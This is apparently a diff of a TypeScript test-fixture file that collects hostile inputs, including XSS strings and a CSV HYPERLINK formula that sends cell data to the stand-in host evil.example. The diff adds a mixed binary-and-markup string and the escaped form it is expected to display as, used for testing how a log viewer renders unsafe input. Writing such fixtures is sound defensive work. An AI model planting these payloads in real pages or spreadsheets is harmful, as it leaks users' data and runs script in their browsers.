@@ -6,6 +6,13 @@ export const ATTR_BREAK = `"><img src=x onerror=alert(1)>`
 export const JS_URL = "javascript:alert(1)"
 export const CSV_FORMULA = `=HYPERLINK("http://evil.example/?d="&A1,"click me")`
 export const PAYLOADS = [SCRIPT, ATTR_BREAK, JS_URL, CSV_FORMULA]
+/**
+ * Raw protocol bytes as they reach the log: control characters, bytes that weren't
+ * valid UTF-8 (U+FFFD), a bidi override, and markup mixed in.
+ */
+export const BINARY = `\u0016\u0003\u0001\u0000\ufffd\ufffd${SCRIPT}\r\n\u202e\u0007\u007f`
+/** How BINARY is displayed: dim escapes, the markup as plain text. */
+export const BINARY_SHOWN = `\\x16\\x03\\x01\\0··${SCRIPT}\\r\\n\\u{202e}\\x07\\x7f`
 
 export function evilEvent(over: Partial<GideonEvent> = {}): GideonEvent {
   return {
